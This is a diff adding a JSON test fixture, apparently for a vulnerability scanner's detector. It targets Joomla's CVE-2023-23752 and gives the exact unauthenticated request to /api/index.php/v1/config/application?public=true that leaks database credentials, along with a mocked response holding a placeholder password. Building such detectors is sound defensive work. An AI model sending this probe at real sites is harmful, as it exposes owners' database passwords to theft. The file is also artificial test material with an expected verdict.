@@ -1,0 +1,38 @@
+{
+ "id": "hacktricks-joomla-api-config",
+ "source": "hacktricks",
+ "url": "https://hacktricks.wiki/en/network-services-pentesting/pentesting-web/joomla.html",
+ "technique": "Joomla's API config endpoint answers an unauthenticated caller: /api/index.php/v1/config/application?public=true returns the application configuration, including the database password, the article's CVE-2023-23752 exposure.",
+ "request": {
+  "method": "GET",
+  "path": "/api/index.php/v1/config/application",
+  "query": "public=true"
+ },
+ "response": {
+  "status": 404,
+  "body": "not found"
+ },
+ "routes": {
+  "/api/index.php/v1/config/application": {
+   "status": 200,
+   "body_json": {
+    "data": {
+     "attributes": {
+      "dbtype": "mysqli",
+      "host": "db.internal",
+      "user": "joomla",
+      "password": "udjat-joomla-pass",
+      "dbprefix": "jos_"
+     }
+    }
+   }
+  }
+ },
+ "detector": "config_disclosure_probe",
+ "profile": {
+  "routes": {
+   "config": "/api/index.php/v1/config/application?public=true"
+  }
+ },
+ "expected": "confirmed"
+}
